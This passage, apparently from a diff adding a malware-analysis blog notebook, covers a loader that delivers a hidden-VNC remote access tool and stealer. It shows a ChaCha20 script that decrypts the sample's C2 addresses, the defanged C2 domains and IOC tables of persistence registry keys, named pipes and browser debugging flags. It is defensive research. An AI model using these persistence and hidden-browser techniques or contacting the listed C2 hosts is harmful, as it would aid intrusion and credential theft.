+    <span class="n">s</span><span class="p">[</span><span class="n">a</span><span class="p">]</span> <span class="o">=</span> <span class="p">(</span><span class="n">s</span><span class="p">[</span><span class="n">a</span><span class="p">]</span> <span class="o">+</span> <span class="n">s</span><span class="p">[</span><span class="n">b</span><span class="p">])</span> <span class="o">&amp;</span> <span class="mh">0xffffffff</span><span class="p">;</span> <span class="n">s</span><span class="p">[</span><span class="n">d</span><span class="p">]</span> <span class="o">=</span> <span class="n">rotl</span><span class="p">(</span><span class="n">s</span><span class="p">[</span><span class="n">d</span><span class="p">]</span> <span class="o">^</span> <span class="n">s</span><span class="p">[</span><span class="n">a</span><span class="p">],</span> <span class="mi">16</span><span class="p">)</span>
+    <span class="n">s</span><span class="p">[</span><span class="n">c</span><span class="p">]</span> <span class="o">=</span> <span class="p">(</span><span class="n">s</span><span class="p">[</span><span class="n">c</span><span class="p">]</span> <span class="o">+</span> <span class="n">s</span><span class="p">[</span><span class="n">d</span><span class="p">])</span> <span class="o">&amp;</span> <span class="mh">0xffffffff</span><span class="p">;</span> <span class="n">s</span><span class="p">[</span><span class="n">b</span><span class="p">]</span> <span class="o">=</span> <span class="n">rotl</span><span class="p">(</span><span class="n">s</span><span class="p">[</span><span class="n">b</span><span class="p">]</span> <span class="o">^</span> <span class="n">s</span><span class="p">[</span><span class="n">c</span><span class="p">],</span> <span class="mi">12</span><span class="p">)</span>
+    <span class="n">s</span><span class="p">[</span><span class="n">a</span><span class="p">]</span> <span class="o">=</span> <span class="p">(</span><span class="n">s</span><span class="p">[</span><span class="n">a</span><span class="p">]</span> <span class="o">+</span> <span class="n">s</span><span class="p">[</span><span class="n">b</span><span class="p">])</span> <span class="o">&amp;</span> <span class="mh">0xffffffff</span><span class="p">;</span> <span class="n">s</span><span class="p">[</span><span class="n">d</span><span class="p">]</span> <span class="o">=</span> <span class="n">rotl</span><span class="p">(</span><span class="n">s</span><span class="p">[</span><span class="n">d</span><span class="p">]</span> <span class="o">^</span> <span class="n">s</span><span class="p">[</span><span class="n">a</span><span class="p">],</span> <span class="mi">8</span><span class="p">)</span>
+    <span class="n">s</span><span class="p">[</span><span class="n">c</span><span class="p">]</span> <span class="o">=</span> <span class="p">(</span><span class="n">s</span><span class="p">[</span><span class="n">c</span><span class="p">]</span> <span class="o">+</span> <span class="n">s</span><span class="p">[</span><span class="n">d</span><span class="p">])</span> <span class="o">&amp;</span> <span class="mh">0xffffffff</span><span class="p">;</span> <span class="n">s</span><span class="p">[</span><span class="n">b</span><span class="p">]</span> <span class="o">=</span> <span class="n">rotl</span><span class="p">(</span><span class="n">s</span><span class="p">[</span><span class="n">b</span><span class="p">]</span> <span class="o">^</span> <span class="n">s</span><span class="p">[</span><span class="n">c</span><span class="p">],</span> <span class="mi">7</span><span class="p">)</span>
+
+
+<span class="k">def</span> <span class="nf">chacha_block</span><span class="p">(</span><span class="n">consts_key</span><span class="p">,</span> <span class="n">nonce</span><span class="p">,</span> <span class="n">counter</span><span class="p">):</span>
+    <span class="c1"># ChaCha20 with the sample's own 16-byte constants and 32-byte key (48 bytes total)</span>
+    <span class="n">state</span> <span class="o">=</span> <span class="nb">list</span><span class="p">(</span><span class="n">struct</span><span class="o">.</span><span class="n">unpack</span><span class="p">(</span><span class="s1">'&lt;12I'</span><span class="p">,</span> <span class="n">consts_key</span><span class="p">))</span> <span class="o">+</span> <span class="p">[</span><span class="n">counter</span> <span class="o">&amp;</span> <span class="mh">0xffffffff</span><span class="p">]</span> <span class="o">+</span> <span class="nb">list</span><span class="p">(</span><span class="n">struct</span><span class="o">.</span><span class="n">unpack</span><span class="p">(</span><span class="s1">'&lt;3I'</span><span class="p">,</span> <span class="n">nonce</span><span class="p">))</span>
+    <span class="n">w</span> <span class="o">=</span> <span class="n">state</span><span class="p">[:]</span>
+    <span class="k">for</span> <span class="n">_</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">10</span><span class="p">):</span>
+        <span class="n">quarter</span><span class="p">(</span><span class="n">w</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">4</span><span class="p">,</span> <span class="mi">8</span><span class="p">,</span> <span class="mi">12</span><span class="p">);</span> <span class="n">quarter</span><span class="p">(</span><span class="n">w</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mi">5</span><span class="p">,</span> <span class="mi">9</span><span class="p">,</span> <span class="mi">13</span><span class="p">);</span> <span class="n">quarter</span><span class="p">(</span><span class="n">w</span><span class="p">,</span> <span class="mi">2</span><span class="p">,</span> <span class="mi">6</span><span class="p">,</span> <span class="mi">10</span><span class="p">,</span> <span class="mi">14</span><span class="p">);</span> <span class="n">quarter</span><span class="p">(</span><span class="n">w</span><span class="p">,</span> <span class="mi">3</span><span class="p">,</span> <span class="mi">7</span><span class="p">,</span> <span class="mi">11</span><span class="p">,</span> <span class="mi">15</span><span class="p">)</span>
+        <span class="n">quarter</span><span class="p">(</span><span class="n">w</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">5</span><span class="p">,</span> <span class="mi">10</span><span class="p">,</span> <span class="mi">15</span><span class="p">);</span> <span class="n">quarter</span><span class="p">(</span><span class="n">w</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mi">6</span><span class="p">,</span> <span class="mi">11</span><span class="p">,</span> <span class="mi">12</span><span class="p">);</span> <span class="n">quarter</span><span class="p">(</span><span class="n">w</span><span class="p">,</span> <span class="mi">2</span><span class="p">,</span> <span class="mi">7</span><span class="p">,</span> <span class="mi">8</span><span class="p">,</span> <span class="mi">13</span><span class="p">);</span> <span class="n">quarter</span><span class="p">(</span><span class="n">w</span><span class="p">,</span> <span class="mi">3</span><span class="p">,</span> <span class="mi">4</span><span class="p">,</span> <span class="mi">9</span><span class="p">,</span> <span class="mi">14</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">struct</span><span class="o">.</span><span class="n">pack</span><span class="p">(</span><span class="s1">'&lt;16I'</span><span class="p">,</span> <span class="o">*</span><span class="p">[(</span><span class="n">x</span> <span class="o">+</span> <span class="n">y</span><span class="p">)</span> <span class="o">&amp;</span> <span class="mh">0xffffffff</span> <span class="k">for</span> <span class="n">x</span><span class="p">,</span> <span class="n">y</span> <span class="ow">in</span> <span class="nb">zip</span><span class="p">(</span><span class="n">w</span><span class="p">,</span> <span class="n">state</span><span class="p">)])</span>
+
+
+<span class="k">def</span> <span class="nf">decrypt_string</span><span class="p">(</span><span class="n">consts_key</span><span class="p">,</span> <span class="n">nonce</span><span class="p">,</span> <span class="n">counter</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+    <span class="c1"># every string has its own counter; strings are shorter than 64 bytes or use consecutive blocks</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+    <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="nb">len</span><span class="p">(</span><span class="n">data</span><span class="p">),</span> <span class="mi">64</span><span class="p">):</span>
+        <span class="n">ks</span> <span class="o">=</span> <span class="n">chacha_block</span><span class="p">(</span><span class="n">consts_key</span><span class="p">,</span> <span class="n">nonce</span><span class="p">,</span> <span class="n">counter</span> <span class="o">+</span> <span class="n">i</span> <span class="o">//</span> <span class="mi">64</span><span class="p">)</span>
+        <span class="n">out</span> <span class="o">+=</span> <span class="nb">bytes</span><span class="p">(</span><span class="n">a</span> <span class="o">^</span> <span class="n">b</span> <span class="k">for</span> <span class="n">a</span><span class="p">,</span> <span class="n">b</span> <span class="ow">in</span> <span class="nb">zip</span><span class="p">(</span><span class="n">data</span><span class="p">[</span><span class="n">i</span><span class="p">:</span><span class="n">i</span> <span class="o">+</span> <span class="mi">64</span><span class="p">],</span> <span class="n">ks</span><span class="p">))</span>
+    <span class="k">return</span> <span class="nb">bytes</span><span class="p">(</span><span class="n">out</span><span class="p">)</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="sa">b</span><span class="s1">'</span><span class="se">\0</span><span class="s1">'</span><span class="p">)[</span><span class="mi">0</span><span class="p">]</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">'latin-1'</span><span class="p">)</span>
+
+
+<span class="k">def</span> <span class="nf">read_rva</span><span class="p">(</span><span class="n">pe</span><span class="p">,</span> <span class="n">rva</span><span class="p">,</span> <span class="n">size</span><span class="p">):</span>
+    <span class="k">return</span> <span class="n">pe</span><span class="o">.</span><span class="n">get_data</span><span class="p">(</span><span class="n">rva</span><span class="p">,</span> <span class="n">size</span><span class="p">)</span>
+</pre></div>
+
+    </div>
+</div>
+</div>
+
+</div>
+    
+
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<p>Decrypt the three C2 table entries of build <code>070</code>:</p>
+
+</div>
+</div>
+</div>
+    
+    
+<div class="cell border-box-sizing code_cell rendered">
+<div class="input">
+
+<div class="inner_cell">
+    <div class="input_area">
+<div class=" highlight hl-python"><pre><span></span><span class="n">SAMPLE</span> <span class="o">=</span> <span class="s1">'92df17cb94b77374408e52e2f1ed3b994f04e42bb2b2d8f2b9d235e4b4ae537c'</span>
+<span class="n">CONSTS_KEY_RVA</span> <span class="o">=</span> <span class="mh">0x9C3C0</span>                        <span class="c1"># 48 bytes: 16-byte constants + 32-byte key</span>
+<span class="n">NONCE</span> <span class="o">=</span> <span class="nb">bytes</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="s1">'30d7086694d77c1fd6330f3d'</span><span class="p">)</span>
+<span class="c1"># C2 table descriptors: {pointer, length, counter}</span>
+<span class="n">C2_TABLE</span> <span class="o">=</span> <span class="p">[(</span><span class="mh">0x99A98</span><span class="p">,</span> <span class="mh">0x1B</span><span class="p">,</span> <span class="mh">0x9613CEE1</span><span class="p">),</span> <span class="p">(</span><span class="mh">0x99AB8</span><span class="p">,</span> <span class="mh">0x1C</span><span class="p">,</span> <span class="mh">0x9613CEE2</span><span class="p">),</span> <span class="p">(</span><span class="mh">0x99AD8</span><span class="p">,</span> <span class="mh">0x1C</span><span class="p">,</span> <span class="mh">0x9613CEE3</span><span class="p">)]</span>
+
+<span class="n">pe</span> <span class="o">=</span> <span class="n">pefile</span><span class="o">.</span><span class="n">PE</span><span class="p">(</span><span class="n">SAMPLE</span><span class="p">)</span>
+<span class="n">consts_key</span> <span class="o">=</span> <span class="n">read_rva</span><span class="p">(</span><span class="n">pe</span><span class="p">,</span> <span class="n">CONSTS_KEY_RVA</span><span class="p">,</span> <span class="mi">48</span><span class="p">)</span>
+<span class="k">for</span> <span class="n">ptr</span><span class="p">,</span> <span class="n">length</span><span class="p">,</span> <span class="n">counter</span> <span class="ow">in</span> <span class="n">C2_TABLE</span><span class="p">:</span>
+    <span class="n">url</span> <span class="o">=</span> <span class="n">decrypt_string</span><span class="p">(</span><span class="n">consts_key</span><span class="p">,</span> <span class="n">NONCE</span><span class="p">,</span> <span class="n">counter</span><span class="p">,</span> <span class="n">read_rva</span><span class="p">(</span><span class="n">pe</span><span class="p">,</span> <span class="n">ptr</span><span class="p">,</span> <span class="n">length</span><span class="p">))</span>
+    <span class="nb">print</span><span class="p">(</span><span class="nb">hex</span><span class="p">(</span><span class="n">counter</span><span class="p">),</span> <span class="n">url</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span><span class="s1">'.'</span><span class="p">,</span> <span class="s1">'[.]'</span><span class="p">))</span>
+</pre></div>
+
+    </div>
+</div>
+</div>
+
+<div class="output_wrapper">
+<div class="output">
+
+<div class="output_area">
+
+<div class="output_subarea output_stream output_stdout output_text">
+<pre>0x9613cee1 wss://hegweagfvwqga[.]com/ws
+0x9613cee2 wss://fgsdgeasbhjasg[.]com/ws
+0x9613cee3 wss://fgsdgeasbhjasg[.]com/ws
+</pre>
+</div>
+</div>
+
+</div>
+</div>
+
+</div>
+    
+
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="IOCs">
+<a class="anchor" href="#IOCs" aria-hidden="true"><span class="octicon octicon-link"></span></a>IOCs<a class="anchor-link" href="#IOCs"> </a>
+</h2>
+<h3 id="Network">
+<a class="anchor" href="#Network" aria-hidden="true"><span class="octicon octicon-link"></span></a>Network<a class="anchor-link" href="#Network"> </a>
+</h3>
+<table>
+<thead>
+<tr>
+<th>Indicator</th>
+<th>Notes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>hegweagfvwqga[.]com</code></td>
+<td>HVNC C2 (<code>wss://.../ws</code>), stealer exfiltration</td>
+</tr>
+<tr>
+<td><code>fgsdgeasbhjasg[.]com</code></td>
+<td>HVNC C2, stealer exfiltration</td>
+</tr>
+<tr>
+<td><code>haladgfwdgagasfa[.]com</code></td>
+<td>HVNC C2, stealer exfiltration</td>
+</tr>
+<tr>
+<td><code>lenaogfkalgklagl[.]com</code></td>
+<td>HVNC C2, stealer exfiltration</td>
+</tr>
+<tr>
+<td><code>meloafgagagbmsd[.]com</code></td>
+<td>HVNC C2</td>
+</tr>
+<tr>
+<td><code>meynonewluslowtop[.]com</code></td>
+<td>HVNC C2</td>
+</tr>
+<tr>
+<td><code>salobakodasofne[.]com</code></td>
+<td>HVNC C2 (version 1)</td>
+</tr>
+<tr>
+<td><code>ajdbsgjlgbdfgsdlfkbskldf[.]com</code></td>
+<td>HVNC C2 (version 1)</td>
+</tr>
+<tr>
+<td><code>ksgksgagsadgwesgoasdgbpkm[.]com</code></td>
+<td>HVNC C2</td>
+</tr>
+<tr>
+<td><code>belmenloradingo[.]com</code></td>
+<td>HVNC C2 (version 3, generation 2 chain)</td>
+</tr>
+<tr>
+<td><code>belmenloradingonew[.]com</code></td>
+<td>HVNC C2 (version 3, generation 2 chain)</td>
+</tr>
+<tr>
+<td><code>c195af5d97d6ca29871bcc87062ad987</code></td>
+<td>JA3 of the HVNC's TLS client (single cipher suite <code>0x1301</code>), all versions</td>
+</tr>
+<tr>
+<td><code>POST https://&lt;C2&gt;:8443/api/v2/report/diagnostic?c=...&amp;id=...&amp;o=...&amp;t=...</code></td>
+<td>Stealer upload, <code>application/octet-stream</code>, Chrome 144 User-Agent</td>
+</tr>
+<tr>
+<td>DoH <code>POST /dns-query</code> to 8.8.8.8 or 1.1.1.1 by IP</td>
+<td>From a non-browser process; includes a TXT query for <code>google.com</code>
+</td>
+</tr>
+<tr>
+<td>
+<code>GET /json</code> to <code>127.0.0.1:9222</code>
+</td>
+<td>DevTools control of the hidden browser, from a non-browser process</td>
+</tr>
+</tbody>
+</table>
+<p>All C2 domains were registered at Ultahost and sit behind Cloudflare.</p>
+<h3 id="Host">
+<a class="anchor" href="#Host" aria-hidden="true"><span class="octicon octicon-link"></span></a>Host<a class="anchor-link" href="#Host"> </a>
+</h3>
+<table>
+<thead>
+<tr>
+<th>Artefact</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Hidden desktop</td>
+<td>
+<code>D1</code>, <code>D2</code>, ...</td>
+</tr>
+<tr>
+<td>Profile clones</td>
+<td>
+<code>%TEMP%\Profile_&lt;profile name&gt;</code> (never removed)</td>
+</tr>
+<tr>
+<td>Dropped modules</td>
+<td><code>%TEMP%\modules\&lt;name&gt;</code></td>
+</tr>
+<tr>
+<td>Shell pipes</td>
+<td>
+<code>\Device\NamedPipe\S.&lt;8 hex&gt;</code> (stdin), <code>\Device\NamedPipe\A.&lt;8 hex&gt;</code> (stdout and stderr)</td>
+</tr>
+<tr>
+<td>Persistence</td>
+<td>
+<code>HKCU\...\CurrentVersion\Run</code>, <code>HKCU\Environment\UserInitMprLogonScript</code>, <code>HKCU\...\Windows NT\CurrentVersion\Windows\Load</code>, <code>HKCU\Software\Classes\CLSID\{01575CFE-9A55-4003-A5E1-F38D1EBDCBE1}\InprocServer32</code>, or an AtLogon scheduled task running a file in <code>%TEMP%\modules\</code>
+</td>
+</tr>
+<tr>
+<td>Browser command line</td>
+<td><code>--remote-debugging-port=... --remote-allow-origins=* --disable-blink-features=AutomationControlled ... --user-data-dir=...\Profile_...</code></td>
+</tr>
+<tr>
+<td>Process tree</td>
+<td>
+<code>smartscreen.exe</code>, <code>ctfmon.exe</code> or a browser started with <code>explorer.exe</code> as the spoofed parent and then written to</td>
+</tr>
+<tr>
+<td>Stealer</td>
+<td>Browsers started with <code>explorer.exe</code> as parent, then terminated; a DLL whose export directory names <code>chrome_decrypt.dll</code> with export <code>Bootstrap</code>
+</td>
+</tr>
+<tr>
+<td>Injector version resource</td>
+<td>"HardSoft Inc." / "Host Network Service" / <code>hostdiag.exe</code>
+</td>
+</tr>
+</tbody>
+</table>
+<h3 id="File-Traits">
+<a class="anchor" href="#File-Traits" aria-hidden="true"><span class="octicon octicon-link"></span></a>File Traits<a class="anchor-link" href="#File-Traits"> </a>
+</h3>
+<ul>
+<li>
+<p><strong>Crypter:</strong> x64 MSVC GUI EXE of 1.6 to 3.8 MB, imports only the static C runtime's kernel32 set, has a <code>.fptable</code> section, a <code>.rdata</code> section filled with CSS and JavaScript text, and a version resource from a made-up vendor.</p>
+</li>
+<li>
+<p><strong>Loader:</strong> x64 DLL, EntryPoint 0, ImageBase <code>0x13FFF0000</code>, a <code>.pad</code> section, a second PE header in a section at RVA <code>0x10000</code>, and a parameter block starting with <code>0xDF8C3A24</code> in the last section.</p>
+</li>
+<li>
+<p><strong>HVNC:</strong> x64 EXE with a decoy-sized import table. The API hash seed <code>0xD4A1BF6B</code> appears as an immediate many times. The DoH dead-drop XOR key <code>19829c6f78aad7353d884d8f678b956c0a3f4bbce8b414203fc7679b1647368e</code> is in <code>.rdata</code> in every build.</p>
+</li>
+</ul>
+
+</div>
+</div>
+</div>
+</div>
+
+
+
+  </div><a class="u-url" href="/pavokwiloader/hvnc/rat/stealer/loader/2026/12/01/pavokwiloader.html" hidden></a>
+</article>
+
+      </div>
+    </main><footer class="site-footer h-card">
+  <data class="u-url" href="/"></data>
+
+  <div class="wrapper">
+
+    <div class="footer-col-wrapper">
+      <div class="footer-col">
+        <p class="feed-subscribe">
+          <a href="/feed.xml">
+            <svg class="svg-icon orange">
+              <use xlink:href="/assets/minima-social-icons.svg#rss"></use>
+            </svg><span>Subscribe</span>
+          </a>
+        </p>
+      </div>
+      <div class="footer-col">
+        <p></p>
+      </div>
+    </div>
+
+    <div class="social-links"><ul class="social-media-list"></ul>
+</div>
+
+  </div>
+
+</footer>
+</body>
+
+</html>
